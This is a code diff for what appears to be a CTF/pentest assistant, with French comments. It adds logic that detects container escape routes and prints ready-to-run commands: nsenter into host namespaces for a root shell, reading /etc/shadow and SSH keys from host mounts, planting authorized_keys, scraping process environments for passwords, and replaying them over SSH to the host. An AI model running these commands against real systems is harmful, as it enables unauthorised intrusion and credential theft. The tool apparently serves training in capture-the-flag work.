@@ -310,6 +310,9 @@ _CONTAINER = re.compile(r"(?i)/\.dockerenv|/\.containerenv|docker|kubepods|conta
 _DOCKER_SOCK = re.compile(r"/(?:var/)?run/docker\.sock\b")
 _HOST_DISK = re.compile(r"^(?:sd[a-z]|vd[a-z]|nvme\d|xvd[a-z])\w*$")
 _CAP_SYS_ADMIN = 1 << 21
+# PID 1 vu depuis le conteneur : ces noms = init de l'hôte, donc espace de noms PID partagé (--pid=host)
+_HOST_INIT = re.compile(r"(?im)^pid1\s+(?:systemd|init|upstart)\s*$")
+_GATEWAY = re.compile(r"(?m)^gw\s+(\d{1,3}(?:\.\d{1,3}){3})\s*$")
 _ESCAPE_REF = ("https://book.hacktricks.xyz/linux-hardening/privilege-escalation/"
                "docker-security/docker-breakout-privilege-escalation")
 _INTERNAL = re.compile(r"(?m)(?:^|\s)(?:127\.0\.0\.1|::1|localhost):(\d{2,5})\b")
@@ -348,14 +351,18 @@ def _capeff(lines: list[str]) -> int:
     return 0
 
 
-def _container_quests(raw: str, findings: list[dict]) -> list[dict]:
-    """Dans un conteneur : repérer par où sortir (socket, privilèges, disque de l'hôte) et en faire des quêtes.
+def _container_quests(raw: str, findings: list[dict], creds=()) -> list[dict]:
+    """Dans un conteneur : repérer par où sortir (socket, volumes de l'hôte, espace de noms PID partagé,
+    privilèges, disque de l'hôte, réutilisation d'identifiants vers l'hôte) et en faire des quêtes.
     Sinon, une quête d'orientation dit quoi tenter ensuite (variables d'environnement, passerelle de l'hôte)."""
     lines = section(raw, "CONTAINER")
     # La ligne du socket ne prouve rien : un hôte qui fait tourner Docker l'a aussi.
     if not any(_CONTAINER.search(l) for l in lines if not _DOCKER_SOCK.search(l)):
         return []
     out = []
+    caps = _capeff(lines)
+    gw_match = _GATEWAY.search(raw)
+    host = gw_match.group(1) if gw_match else "172.17.0.1"      # l'hôte vu depuis le conteneur
     # Socket Docker monté dans le conteneur : l'API du démon suffit à sortir (sauf si le triage l'a déjà vu).
     sock = next((l for l in lines if _DOCKER_SOCK.search(l) and l.strip()[:1] == "s"), "")
     if sock and not any(f.get("kind") == "socket" for f in findings):
@@ -366,8 +373,41 @@ def _container_quests(raw: str, findings: list[dict]) -> list[dict]:
                    f"docker -H unix://{path} run -v /:/mnt --rm -it alpine chroot /mnt sh")
         q["ref"] = _ESCAPE_REF
         out.append(q)
+    # Volumes de l'hôte montés dans le conteneur : lecture directe de user.txt / clés SSH, ou écriture
+    # d'une clé autorisée. C'est le chemin le plus simple vers l'hôte quand il existe.
+    for line in section(raw, "MOUNTS")[:4]:
+        mp = line.split(" (", 1)[0].strip()
+        if not mp.startswith("/"):
+            continue
+        writable = "(modifiable)" in line
+        q = _quest(f"side:container-mount:{mp}", "pivot", "high" if writable else "medium",
+                   f"Volume de l'hôte monté dans le conteneur : {mp}" + (" (modifiable)" if writable else ""),
+                   (f"Un dossier de l'hôte est monté sur {mp}. " + (
+                       "Tu peux y écrire : dépose ta clé publique dans un .ssh/authorized_keys de l'hôte, "
+                       "ou lis directement user.txt." if writable
+                       else "Lis-y les fichiers de l'hôte : user.txt, clés SSH privées, /etc/shadow.")),
+                   f"ls -la {shlex.quote(mp)}; find {shlex.quote(mp)} \\( -name user.txt -o -name id_rsa "
+                   f"-o -name authorized_keys -o -name shadow \\) 2>/dev/null | head")
+        q["ref"] = _ESCAPE_REF
+        out.append(q)
+    # Espace de noms PID partagé avec l'hôte (--pid=host) : PID 1 est l'init de l'hôte.
+    if _HOST_INIT.search(raw):
+        if caps & _CAP_SYS_ADMIN:
+            q = _quest("side:container-pid", "pivot", "high",
+                       "Espace de noms PID de l'hôte partagé (conteneur privilégié)",
+                       "PID 1 est l'init de l'hôte et le conteneur a CAP_SYS_ADMIN : entre dans les espaces "
+                       "de noms de l'hôte pour un shell root sur la machine.",
+                       "nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/bash")
+            q["ref"] = _ESCAPE_REF
+            out.append(q)
+        else:
+            out.append(_quest("side:container-pid", "pivot", "medium",
+                       "Espace de noms PID de l'hôte partagé",
+                       "PID 1 est l'init de l'hôte : les processus de l'hôte sont visibles. Leurs arguments et "
+                       "leur environnement contiennent souvent un mot de passe à rejouer sur l'hôte.",
+                       "ps -eo pid,user,args 2>/dev/null | grep -iE 'pass|token|-p ' | head; "
+                       "cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n' | grep -iE 'pass|secret|token|key'"))
     # Conteneur privilégié (CAP_SYS_ADMIN) ou disque de l'hôte visible : monter la partition système.
-    caps = _capeff(lines)
     disks = [l.strip() for l in lines if _HOST_DISK.match(l.strip())]
     if caps & _CAP_SYS_ADMIN or disks:
         why = ("Le conteneur a CAP_SYS_ADMIN (lancé en --privileged)" if caps & _CAP_SYS_ADMIN
@@ -380,12 +420,28 @@ def _container_quests(raw: str, findings: list[dict]) -> list[dict]:
                    "fdisk -l; mount /dev/sda1 /mnt && chroot /mnt sh   # adapte /dev/sdaN (voir fdisk -l)")
         q["ref"] = _ESCAPE_REF
         out.append(q)
+    # Identifiants trouvés dans le conteneur : les rejouer en SSH sur l'hôte (pas 127.0.0.1, qui est
+    # le conteneur). C'est souvent la vraie voie vers user.txt quand aucune évasion n'est possible.
+    users = []
+    for c in creds:
+        if c.kind == "mot de passe" and (c.secret or "").strip():
+            u = (c.user or "").strip()
+            if u and u not in users and re.fullmatch(r"[\w.\-]{1,32}", u):
+                users.append(u)
+    if users:
+        listed = " ".join(users[:5])
+        out.append(_quest("side:container-ssh", "pivot", "high",
+                   f"Rejouer les identifiants du conteneur en SSH sur l'hôte ({host})",
+                   f"Des mots de passe ont été trouvés dans le conteneur. L'hôte est joignable en {host} : "
+                   f"teste-les en SSH sur chaque compte ({listed}). 127.0.0.1 est le conteneur, pas l'hôte.",
+                   f"for u in {listed or 'root'}; do echo \"== $u\"; ssh -o StrictHostKeyChecking=no "
+                   f"\"$u\"@{host} id; done"))
     # Orientation : la vraie cible est l'hôte, et quoi faire si rien d'évident ne sort.
     out.append(_quest("side:container", "pivot", "medium", "Tu es dans un conteneur",
-                      "La vraie cible est l'hôte. Pas de sortie évidente ? Regarde les variables "
-                      "d'environnement (mots de passe), le socket Docker, et joins la passerelle "
-                      "(souvent 172.17.0.1) pour atteindre les services de l'hôte.",
-                      "ip route | grep default; env | grep -iE 'pass|secret|token|key'"))
+                      f"La vraie cible est l'hôte ({host}). Pas de sortie évidente ? Regarde les variables "
+                      "d'environnement et les configs d'appli (mots de passe réutilisables), le socket Docker, "
+                      f"et rejoue tout identifiant trouvé en SSH sur l'hôte ({host}) pour atteindre user.txt.",
+                      f"env | grep -iE 'pass|secret|token|key'; ip route 2>/dev/null | grep default"))
     return out
 
 
@@ -396,7 +452,7 @@ def _extra_quests(state: State) -> list[dict]:
         return []
     out = []
     is_root = bool(re.search(r"(?m)^uid=0\(", raw))
-    out += _container_quests(raw, pv.get("findings", []))
+    out += _container_quests(raw, pv.get("findings", []), state.creds or [])
     for port in sorted(set(_INTERNAL.findall("\n".join(section(raw, "NET")) or raw))):
         if port not in ("22", "80", "443") and len(out) < 8:
             q = _quest(f"side:int:{port}", "pivot", "medium", f"Service interne sur le port {port}",
